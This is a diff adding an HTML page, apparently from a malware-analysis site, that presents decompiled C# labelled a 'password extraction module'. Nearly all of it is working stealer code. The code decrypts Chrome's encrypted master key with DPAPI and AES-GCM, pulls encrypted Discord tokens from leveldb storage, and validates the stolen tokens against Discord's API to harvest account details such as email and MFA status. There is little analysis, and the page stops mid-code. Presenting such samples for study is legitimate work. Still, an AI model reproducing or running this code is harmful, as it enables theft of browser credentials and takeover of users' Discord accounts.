@@ -1,0 +1,1482 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Code Analysis 02 - Password Extraction</title>
+    <link rel="stylesheet" href="../style.css">
+    <link rel="stylesheet" href="../prism/prism.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Share+Tech+Mono&display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="scanlines"></div>
+    
+    <!-- Языковой переключатель -->
+    <div class="lang-switcher">
+        <button class="lang-btn active" data-lang="en">EN</button>
+        <button class="lang-btn" data-lang="ru">RU</button>
+    </div>
+    
+    <div class="container">
+        <header class="header">
+            <h1 class="title">
+                <i class="fas fa-code"></i>
+                MALWARE CODE ANALYSIS - MODULE 02
+            </h1>
+            <div class="terminal-prompt">
+                <span class="prompt">root@code-analysis:~$</span>
+                <span class="command typing">analyze --module=password_extraction</span>
+            </div>
+        </header>
+
+        <main class="main-content">
+            <div class="code-navigation">
+                <a href="../index.html" class="nav-btn">
+                    <i class="fas fa-arrow-left"></i>
+                    <span data-i18n="back_to_analysis">BACK TO ANALYSIS</span>
+                </a>
+                <div class="nav-links">
+                    <a href="code1.html" class="nav-link">Module 01</a>
+                    <a href="code2.html" class="nav-link active">Module 02</a>
+                    <a href="code3.html" class="nav-link">Module 03</a>
+                    <a href="code4.html" class="nav-link">Module 04</a>
+                </div>
+            </div>
+
+            <div class="code-analysis">
+                <div class="analysis-header">
+                    <h2><i class="fas fa-key"></i> PASSWORD EXTRACTION MODULE</h2>
+                    <div class="severity-badge critical" data-i18n="critical_severity">CRITICAL SEVERITY</div>
+                </div>
+                
+                <div class="module-info">
+                    <div class="info-item">
+                        <i class="fas fa-bug"></i>
+                        <strong data-i18n="purpose">Purpose:</strong> Extract saved passwords from browsers
+                    </div>
+                    <div class="info-item">
+                        <i class="fas fa-shield-alt"></i>
+                        <strong data-i18n="target">Target:</strong> Chrome Password Manager, Firefox Logins
+                    </div>
+                    <div class="info-item">
+                        <i class="fas fa-exclamation-triangle"></i>
+                        <strong data-i18n="risk">Risk:</strong> Complete credential compromise
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            <i class="fas fa-file-code"></i>
+                            Class154.cs - Password Extraction Logic
+                        </div>
+                        <div class="code-meta">
+                            <span class="meta-item">
+                                <i class="fas fa-code-branch"></i>
+                                Line 219
+                            </span>
+                            <span class="meta-item">
+                                <i class="fas fa-calendar"></i>
+                                Last modified: 2025-12-28
+                            </span>
+                        </div>
+                    </div>
+                    
+                    <pre class="line-numbers"><code class="language-csharp">
+using System;
+using System.Collections;
+using System.Collections.Generic;
+using System.Diagnostics;
+using System.IO;
+using System.Linq;
+using System.Net.Http;
+using System.Net.Http.Headers;
+using System.Runtime.CompilerServices;
+using System.Runtime.InteropServices;
+using System.Security.Cryptography;
+using System.Text;
+using System.Text.RegularExpressions;
+using System.Threading.Tasks;
+using Microsoft.CSharp.RuntimeBinder;
+
+// Token: 0x02000145 RID: 325
+internal sealed class Class154
+{
+	// Token: 0x06000717 RID: 1815 RVA: 0x00053018 File Offset: 0x00051218
+	static Class154()
+	{
+		Class154.httpClient_0.DefaultRequestHeaders.Accept.Add(new MediaTypeWithQualityHeaderValue("application/json"));
+		Class154.httpClient_0.DefaultRequestHeaders.UserAgent.ParseAdd("Mozilla/5.0 (iPhone; CPU iPhone OS 16_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) CriOS/99.0.4844.47 Mobile/15E148 Safari/604.1");
+		Class154.list_0 = new List<Struct89>();
+	}
+
+	// Token: 0x06000719 RID: 1817 RVA: 0x00053090 File Offset: 0x00051290
+	internal static Task<Struct89[]> smethod_0()
+	{
+		Class154.Struct74 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder<Struct89[]>.Create();
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct74>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x0600071A RID: 1818 RVA: 0x000530DC File Offset: 0x000512DC
+	private static Task smethod_1()
+	{
+		Class154.Struct71 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder.Create();
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct71>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x0600071B RID: 1819 RVA: 0x00053128 File Offset: 0x00051328
+	private static Task smethod_2(string string_2)
+	{
+		Class154.Struct76 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct76>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x0600071C RID: 1820 RVA: 0x00053180 File Offset: 0x00051380
+	private static Task smethod_3(string string_2)
+	{
+		Class154.Struct69 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct69>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x0600071D RID: 1821 RVA: 0x000531D8 File Offset: 0x000513D8
+	private static Task smethod_4(string string_2)
+	{
+		Class154.Struct72 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct72>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x0600071E RID: 1822 RVA: 0x00053230 File Offset: 0x00051430
+	private static string smethod_5(byte[] byte_0, byte[] byte_1)
+	{
+		string result;
+		try
+		{
+			byte[] array = byte_0.Skip(15).ToArray<byte>();
+			byte[] byte_2 = ProtectedData.Unprotect(byte_1, null, DataProtectionScope.CurrentUser);
+			byte[] byte_3 = byte_0.Skip(3).Take(12).ToArray<byte>();
+			byte[] array2 = array.Skip(array.Length - 16).ToArray<byte>();
+			array = array.Take(array.Length - array2.Length).ToArray<byte>();
+			byte[] bytes = new Class202().method_0(byte_2, byte_3, null, array, array2);
+			result = Encoding.UTF8.GetString(bytes);
+		}
+		catch
+		{
+			result = string.Empty;
+		}
+		return result;
+	}
+
+	// Token: 0x0600071F RID: 1823 RVA: 0x00053318 File Offset: 0x00051518
+	private static Task<string[]> smethod_6(string string_2)
+	{
+		Class154.Struct73 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder<string[]>.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct73>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x06000720 RID: 1824 RVA: 0x00053370 File Offset: 0x00051570
+	private static Task<Struct101[]> smethod_7(string string_2)
+	{
+		Class154.Struct75 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder<Struct101[]>.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct75>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x06000721 RID: 1825 RVA: 0x000533C8 File Offset: 0x000515C8
+	private static Task smethod_8(string string_2)
+	{
+		Class154.Struct70 @struct;
+		@struct.asyncTaskMethodBuilder_0 = AsyncTaskMethodBuilder.Create();
+		@struct.string_0 = string_2;
+		@struct.int_0 = -1;
+		@struct.asyncTaskMethodBuilder_0.Start<Class154.Struct70>(ref @struct);
+		return @struct.asyncTaskMethodBuilder_0.Task;
+	}
+
+	// Token: 0x06000722 RID: 1826 RVA: 0x00053420 File Offset: 0x00051620
+	private static void smethod_9()
+	{
+		Class154.list_0 = Class154.list_0.GroupBy(new Func<Struct89, string>(Class154.Class155.class155_0.method_0)).Select(new Func<IGrouping<string, Struct89>, Struct89>(Class154.Class155.class155_0.method_1)).ToList<Struct89>();
+	}
+
+	// Token: 0x0400074E RID: 1870
+	private static readonly string string_0 = Environment.GetFolderPath(Environment.SpecialFolder.ApplicationData);
+
+	// Token: 0x0400074F RID: 1871
+	private static readonly string string_1 = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+
+	// Token: 0x04000750 RID: 1872
+	private static readonly HttpClient httpClient_0 = new HttpClient();
+
+	// Token: 0x04000751 RID: 1873
+	private static List<Struct89> list_0;
+
+	// Token: 0x02000146 RID: 326
+	[Serializable]
+	private sealed class Class155
+	{
+		// Token: 0x06000725 RID: 1829 RVA: 0x00007CD9 File Offset: 0x00005ED9
+		internal string method_0(Struct89 struct89_0)
+		{
+			return struct89_0.string_6;
+		}
+
+		// Token: 0x06000726 RID: 1830 RVA: 0x00007CE4 File Offset: 0x00005EE4
+		internal Struct89 method_1(IGrouping<string, Struct89> igrouping_0)
+		{
+			return igrouping_0.First<Struct89>();
+		}
+
+		// Token: 0x04000752 RID: 1874
+		public static readonly Class154.Class155 class155_0 = new Class154.Class155();
+
+		// Token: 0x04000753 RID: 1875
+		public static Func<Struct89, string> func_0;
+
+		// Token: 0x04000754 RID: 1876
+		public static Func<IGrouping<string, Struct89>, Struct89> func_1;
+	}
+
+	// Token: 0x02000147 RID: 327
+	private static class Class156
+	{
+		// Token: 0x04000755 RID: 1877
+		public static CallSite<Func<CallSite, object, string, object>> callSite_0;
+
+		// Token: 0x04000756 RID: 1878
+		public static CallSite<Func<CallSite, object, string, object>> callSite_1;
+
+		// Token: 0x04000757 RID: 1879
+		public static CallSite<Func<CallSite, object, string>> callSite_2;
+	}
+
+	// Token: 0x02000148 RID: 328
+	[StructLayout(LayoutKind.Auto)]
+	private struct Struct69 : IAsyncStateMachine
+	{
+		// Token: 0x06000727 RID: 1831 RVA: 0x00053484 File Offset: 0x00051684
+		void IAsyncStateMachine.MoveNext()
+		{
+			int num = this.int_0;
+			try
+			{
+				string path;
+				if (num > 2)
+				{
+					if (num == 3)
+					{
+						goto IL_1F6;
+					}
+					this.class158_0 = new Class154.Class158();
+					this.class158_0.string_1 = new string[]
+					{
+						".log",
+						".ldb"
+					};
+					this.regex_0 = new Regex("dQw4w9WgXcQ:[^.*\\['(.*)'\\].*$][^\"]*", RegexOptions.Compiled);
+					this.list_0 = new List<Task>();
+					this.list_1 = new List<string>();
+					path = Path.Combine(this.string_0, "Local State");
+					this.class158_0.string_0 = Path.Combine(this.string_0, "Local Storage", "leveldb");
+					if (!File.Exists(path) || !Directory.Exists(this.class158_0.string_0))
+					{
+						goto IL_788;
+					}
+				}
+				TaskAwaiter awaiter3;
+				try
+				{
+					TaskAwaiter<string[]> awaiter;
+					string result;
+					switch (num)
+					{
+					case 0:
+						break;
+					case 1:
+					{
+						awaiter = this.taskAwaiter_1;
+						this.taskAwaiter_1 = default(TaskAwaiter<string[]>);
+						int num2 = -1;
+						num = -1;
+						this.int_0 = num2;
+						goto IL_473;
+					}
+					case 2:
+						IL_76A:
+						try
+						{
+							if (num != 2)
+							{
+								this.streamReader_0 = new StreamReader(this.fileStream_0);
+							}
+							try
+							{
+								TaskAwaiter<string> awaiter2;
+								if (num != 2)
+								{
+									awaiter2 = this.streamReader_0.ReadToEndAsync().GetAwaiter();
+									if (!awaiter2.IsCompleted)
+									{
+										int num3 = 2;
+										num = 2;
+										this.int_0 = num3;
+										this.taskAwaiter_0 = awaiter2;
+										this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter<string>, Class154.Struct69>(ref awaiter2, ref this);
+										return;
+									}
+								}
+								else
+								{
+									awaiter2 = this.taskAwaiter_0;
+									this.taskAwaiter_0 = default(TaskAwaiter<string>);
+									int num4 = -1;
+									num = -1;
+									this.int_0 = num4;
+								}
+								result = awaiter2.GetResult();
+							}
+							finally
+							{
+								if (num < 0 && this.streamReader_0 != null)
+								{
+									((IDisposable)this.streamReader_0).Dispose();
+								}
+							}
+							this.streamReader_0 = null;
+						}
+						finally
+						{
+							if (num < 0 && this.fileStream_0 != null)
+							{
+								((IDisposable)this.fileStream_0).Dispose();
+							}
+						}
+						this.fileStream_0 = null;
+						if (!string.IsNullOrWhiteSpace(result))
+						{
+							IEnumerator enumerator = this.regex_0.Matches(result).GetEnumerator();
+							try
+							{
+								while (enumerator.MoveNext())
+								{
+									object obj = enumerator.Current;
+									string text = ((Match)obj).Value;
+									if (text.EndsWith("\\"))
+									{
+										text = text.Take(text.Length - 1).ToString();
+									}
+									text = Class154.smethod_5(Convert.FromBase64String(text.Split(new string[]
+									{
+										"dQw4w9WgXcQ:"
+									}, StringSplitOptions.None)[1]), this.byte_0);
+									if (!this.list_1.Contains(text) && !string.IsNullOrWhiteSpace(text))
+									{
+										this.list_0.Add(Class154.smethod_8(text));
+										this.list_1.Add(text);
+									}
+								}
+							}
+							finally
+							{
+								if (num < 0)
+								{
+									IDisposable disposable = enumerator as IDisposable;
+									if (disposable != null)
+									{
+										disposable.Dispose();
+									}
+								}
+							}
+						}
+						this.int_1++;
+						goto IL_71C;
+					default:
+						this.fileStream_0 = new FileStream(path, FileMode.Open, FileAccess.Read, FileShare.ReadWrite);
+						break;
+					}
+					try
+					{
+						if (num != 0)
+						{
+							this.streamReader_0 = new StreamReader(this.fileStream_0);
+						}
+						try
+						{
+							TaskAwaiter<string> awaiter2;
+							if (num != 0)
+							{
+								awaiter2 = this.streamReader_0.ReadToEndAsync().GetAwaiter();
+								if (!awaiter2.IsCompleted)
+								{
+									int num5 = 0;
+									num = 0;
+									this.int_0 = num5;
+									this.taskAwaiter_0 = awaiter2;
+									this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter<string>, Class154.Struct69>(ref awaiter2, ref this);
+									return;
+								}
+							}
+							else
+							{
+								awaiter2 = this.taskAwaiter_0;
+								this.taskAwaiter_0 = default(TaskAwaiter<string>);
+								int num6 = -1;
+								num = -1;
+								this.int_0 = num6;
+							}
+							result = awaiter2.GetResult();
+							goto IL_258;
+							IL_1F6:
+							awaiter3 = this.taskAwaiter_2;
+							this.taskAwaiter_2 = default(TaskAwaiter);
+							int num7 = -1;
+							num = -1;
+							this.int_0 = num7;
+							IL_225:
+							awaiter3.GetResult();
+							goto IL_836;
+						}
+						finally
+						{
+							if (num < 0 && this.streamReader_0 != null)
+							{
+								((IDisposable)this.streamReader_0).Dispose();
+							}
+						}
+						IL_258:
+						this.streamReader_0 = null;
+					}
+					finally
+					{
+						if (num < 0 && this.fileStream_0 != null)
+						{
+							((IDisposable)this.fileStream_0).Dispose();
+						}
+					}
+					this.fileStream_0 = null;
+					object arg = Class114.smethod_0(result);
+					if (Class154.Class156.callSite_2 == null)
+					{
+						Class154.Class156.callSite_2 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+					}
+					Func<CallSite, object, string> target = Class154.Class156.callSite_2.Target;
+					CallSite callSite_ = Class154.Class156.callSite_2;
+					if (Class154.Class156.callSite_1 == null)
+					{
+						Class154.Class156.callSite_1 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+						{
+							CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+							CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+						}));
+					}
+					Func<CallSite, object, string, object> target2 = Class154.Class156.callSite_1.Target;
+					CallSite callSite_2 = Class154.Class156.callSite_1;
+					if (Class154.Class156.callSite_0 == null)
+					{
+						Class154.Class156.callSite_0 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+						{
+							CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+							CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+						}));
+					}
+					this.byte_0 = Convert.FromBase64String(target(callSite_, target2(callSite_2, Class154.Class156.callSite_0.Target(Class154.Class156.callSite_0, arg, "os_crypt"), "encrypted_key"))).Skip(5).ToArray<byte>();
+					awaiter = Task.Run<string[]>(new Func<string[]>(this.class158_0.method_0)).GetAwaiter();
+					if (!awaiter.IsCompleted)
+					{
+						int num8 = 1;
+						num = 1;
+						this.int_0 = num8;
+						this.taskAwaiter_1 = awaiter;
+						this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter<string[]>, Class154.Struct69>(ref awaiter, ref this);
+						return;
+					}
+					IL_473:
+					string[] result2 = awaiter.GetResult();
+					this.string_1 = result2;
+					this.int_1 = 0;
+					IL_71C:
+					if (this.int_1 < this.string_1.Length)
+					{
+						string path2 = this.string_1[this.int_1];
+						this.fileStream_0 = new FileStream(path2, FileMode.Open, FileAccess.Read, FileShare.ReadWrite);
+						goto IL_76A;
+					}
+					this.string_1 = null;
+					this.byte_0 = null;
+				}
+				catch (object obj2)
+				{
+				}
+				IL_788:
+				awaiter3 = Task.WhenAll(this.list_0).GetAwaiter();
+				if (!awaiter3.IsCompleted)
+				{
+					int num9 = 3;
+					num = 3;
+					this.int_0 = num9;
+					this.taskAwaiter_2 = awaiter3;
+					this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter, Class154.Struct69>(ref awaiter3, ref this);
+					return;
+				}
+				goto IL_225;
+			}
+			catch (Exception exception)
+			{
+				this.int_0 = -2;
+				this.class158_0 = null;
+				this.regex_0 = null;
+				this.list_0 = null;
+				this.list_1 = null;
+				this.asyncTaskMethodBuilder_0.SetException(exception);
+				return;
+			}
+			IL_836:
+			this.int_0 = -2;
+			this.class158_0 = null;
+			this.regex_0 = null;
+			this.list_0 = null;
+			this.list_1 = null;
+			this.asyncTaskMethodBuilder_0.SetResult();
+		}
+
+		// Token: 0x06000728 RID: 1832 RVA: 0x00007CEF File Offset: 0x00005EEF
+		[DebuggerHidden]
+		void IAsyncStateMachine.SetStateMachine(IAsyncStateMachine stateMachine)
+		{
+			this.asyncTaskMethodBuilder_0.SetStateMachine(stateMachine);
+		}
+
+		// Token: 0x04000758 RID: 1880
+		public int int_0;
+
+		// Token: 0x04000759 RID: 1881
+		public AsyncTaskMethodBuilder asyncTaskMethodBuilder_0;
+
+		// Token: 0x0400075A RID: 1882
+		public string string_0;
+
+		// Token: 0x0400075B RID: 1883
+		private Class154.Class158 class158_0;
+
+		// Token: 0x0400075C RID: 1884
+		private Regex regex_0;
+
+		// Token: 0x0400075D RID: 1885
+		private List<Task> list_0;
+
+		// Token: 0x0400075E RID: 1886
+		private List<string> list_1;
+
+		// Token: 0x0400075F RID: 1887
+		private byte[] byte_0;
+
+		// Token: 0x04000760 RID: 1888
+		private FileStream fileStream_0;
+
+		// Token: 0x04000761 RID: 1889
+		private StreamReader streamReader_0;
+
+		// Token: 0x04000762 RID: 1890
+		private TaskAwaiter<string> taskAwaiter_0;
+
+		// Token: 0x04000763 RID: 1891
+		private TaskAwaiter<string[]> taskAwaiter_1;
+
+		// Token: 0x04000764 RID: 1892
+		private string[] string_1;
+
+		// Token: 0x04000765 RID: 1893
+		private int int_1;
+
+		// Token: 0x04000766 RID: 1894
+		private TaskAwaiter taskAwaiter_2;
+	}
+
+	// Token: 0x02000149 RID: 329
+	private sealed class Class157
+	{
+		// Token: 0x0600072A RID: 1834 RVA: 0x00007D03 File Offset: 0x00005F03
+		internal string[] method_0()
+		{
+			return Directory.GetDirectories(this.string_0, "leveldb", SearchOption.AllDirectories);
+		}
+
+		// Token: 0x0600072B RID: 1835 RVA: 0x00007D1D File Offset: 0x00005F1D
+		internal bool method_1(string string_2)
+		{
+			return this.string_1.Contains(Path.GetExtension(string_2));
+		}
+
+		// Token: 0x04000767 RID: 1895
+		public string string_0;
+
+		// Token: 0x04000768 RID: 1896
+		public string[] string_1;
+
+		// Token: 0x04000769 RID: 1897
+		public Func<string, bool> func_0;
+	}
+
+	// Token: 0x0200014A RID: 330
+	[StructLayout(LayoutKind.Auto)]
+	private struct Struct70 : IAsyncStateMachine
+	{
+		// Token: 0x0600072C RID: 1836 RVA: 0x00053DB8 File Offset: 0x00051FB8
+		void IAsyncStateMachine.MoveNext()
+		{
+			int num = this.int_0;
+			try
+			{
+				if (num > 3)
+				{
+					this.httpRequestMessage_0 = new HttpRequestMessage(HttpMethod.Get, "https://discord.com/api/v10/users/@me");
+				}
+				try
+				{
+					if (num > 3)
+					{
+						this.httpRequestMessage_0.Headers.Authorization = AuthenticationHeaderValue.Parse(this.string_0);
+					}
+					try
+					{
+						TaskAwaiter<HttpResponseMessage> awaiter;
+						TaskAwaiter<string> awaiter2;
+						TaskAwaiter<string[]> awaiter3;
+						TaskAwaiter<Struct101[]> awaiter4;
+						switch (num)
+						{
+						case 0:
+						{
+							awaiter = this.taskAwaiter_0;
+							this.taskAwaiter_0 = default(TaskAwaiter<HttpResponseMessage>);
+							int num2 = -1;
+							num = -1;
+							this.int_0 = num2;
+							break;
+						}
+						case 1:
+						{
+							awaiter2 = this.taskAwaiter_1;
+							this.taskAwaiter_1 = default(TaskAwaiter<string>);
+							int num3 = -1;
+							num = -1;
+							this.int_0 = num3;
+							goto IL_1AF;
+						}
+						case 2:
+						{
+							awaiter3 = this.taskAwaiter_2;
+							this.taskAwaiter_2 = default(TaskAwaiter<string[]>);
+							int num4 = -1;
+							num = -1;
+							this.int_0 = num4;
+							goto IL_A3D;
+						}
+						case 3:
+						{
+							awaiter4 = this.taskAwaiter_3;
+							this.taskAwaiter_3 = default(TaskAwaiter<Struct101[]>);
+							int num5 = -1;
+							num = -1;
+							this.int_0 = num5;
+							goto IL_AE3;
+						}
+						default:
+							awaiter = Class154.httpClient_0.SendAsync(this.httpRequestMessage_0).GetAwaiter();
+							if (!awaiter.IsCompleted)
+							{
+								int num6 = 0;
+								num = 0;
+								this.int_0 = num6;
+								this.taskAwaiter_0 = awaiter;
+								this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter<HttpResponseMessage>, Class154.Struct70>(ref awaiter, ref this);
+								return;
+							}
+							break;
+						}
+						HttpResponseMessage result = awaiter.GetResult();
+						if (!result.IsSuccessStatusCode)
+						{
+							goto IL_BAD;
+						}
+						awaiter2 = result.Content.ReadAsStringAsync().GetAwaiter();
+						if (!awaiter2.IsCompleted)
+						{
+							int num7 = 1;
+							num = 1;
+							this.int_0 = num7;
+							this.taskAwaiter_1 = awaiter2;
+							this.asyncTaskMethodBuilder_0.AwaitUnsafeOnCompleted<TaskAwaiter<string>, Class154.Struct70>(ref awaiter2, ref this);
+							return;
+						}
+						IL_1AF:
+						object arg = Class114.smethod_0(awaiter2.GetResult());
+						Struct43 @struct = default(Struct43);
+						if (Class154.Class162.callSite_1 == null)
+						{
+							Class154.Class162.callSite_1 = CallSite<Func<CallSite, object, int>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(int), typeof(Class154)));
+						}
+						Func<CallSite, object, int> target = Class154.Class162.callSite_1.Target;
+						CallSite callSite_ = Class154.Class162.callSite_1;
+						if (Class154.Class162.callSite_0 == null)
+						{
+							Class154.Class162.callSite_0 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						@struct.method_9(target(callSite_, Class154.Class162.callSite_0.Target(Class154.Class162.callSite_0, arg, "premium_type")));
+						if (Class154.Class162.callSite_3 == null)
+						{
+							Class154.Class162.callSite_3 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+						}
+						Func<CallSite, object, string> target2 = Class154.Class162.callSite_3.Target;
+						CallSite callSite_2 = Class154.Class162.callSite_3;
+						if (Class154.Class162.callSite_2 == null)
+						{
+							Class154.Class162.callSite_2 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						@struct.method_3(target2(callSite_2, Class154.Class162.callSite_2.Target(Class154.Class162.callSite_2, arg, "username")));
+						if (Class154.Class162.callSite_5 == null)
+						{
+							Class154.Class162.callSite_5 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+						}
+						Func<CallSite, object, string> target3 = Class154.Class162.callSite_5.Target;
+						CallSite callSite_3 = Class154.Class162.callSite_5;
+						if (Class154.Class162.callSite_4 == null)
+						{
+							Class154.Class162.callSite_4 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						@struct.method_5(target3(callSite_3, Class154.Class162.callSite_4.Target(Class154.Class162.callSite_4, arg, "discriminator")));
+						if (Class154.Class162.callSite_7 == null)
+						{
+							Class154.Class162.callSite_7 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+						}
+						Func<CallSite, object, string> target4 = Class154.Class162.callSite_7.Target;
+						CallSite callSite_4 = Class154.Class162.callSite_7;
+						if (Class154.Class162.callSite_6 == null)
+						{
+							Class154.Class162.callSite_6 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						@struct.method_1(target4(callSite_4, Class154.Class162.callSite_6.Target(Class154.Class162.callSite_6, arg, "id")));
+						if (Class154.Class162.callSite_9 == null)
+						{
+							Class154.Class162.callSite_9 = CallSite<Func<CallSite, object, bool>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(bool), typeof(Class154)));
+						}
+						Func<CallSite, object, bool> target5 = Class154.Class162.callSite_9.Target;
+						CallSite callSite_5 = Class154.Class162.callSite_9;
+						if (Class154.Class162.callSite_8 == null)
+						{
+							Class154.Class162.callSite_8 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						@struct.method_7(target5(callSite_5, Class154.Class162.callSite_8.Target(Class154.Class162.callSite_8, arg, "mfa_enabled")));
+						if (Class154.Class162.callSite_11 == null)
+						{
+							Class154.Class162.callSite_11 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+						}
+						Func<CallSite, object, string> target6 = Class154.Class162.callSite_11.Target;
+						CallSite callSite_6 = Class154.Class162.callSite_11;
+						if (Class154.Class162.callSite_10 == null)
+						{
+							Class154.Class162.callSite_10 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+							{
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+								CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+							}));
+						}
+						string string_;
+						if (!string.IsNullOrWhiteSpace(target6(callSite_6, Class154.Class162.callSite_10.Target(Class154.Class162.callSite_10, arg, "email"))))
+						{
+							if (Class154.Class162.callSite_13 == null)
+							{
+								Class154.Class162.callSite_13 = CallSite<Func<CallSite, object, string>>.Create(Binder.Convert(CSharpBinderFlags.ConvertExplicit, typeof(string), typeof(Class154)));
+							}
+							Func<CallSite, object, string> target7 = Class154.Class162.callSite_13.Target;
+							CallSite callSite_7 = Class154.Class162.callSite_13;
+							if (Class154.Class162.callSite_12 == null)
+							{
+								Class154.Class162.callSite_12 = CallSite<Func<CallSite, object, string, object>>.Create(Binder.GetIndex(CSharpBinderFlags.None, typeof(Class154), new CSharpArgumentInfo[]
+								{
+									CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.None, null),
+									CSharpArgumentInfo.Create(CSharpArgumentInfoFlags.UseCompileTimeType | CSharpArgumentInfoFlags.Constant, null)
+								}));
+							}
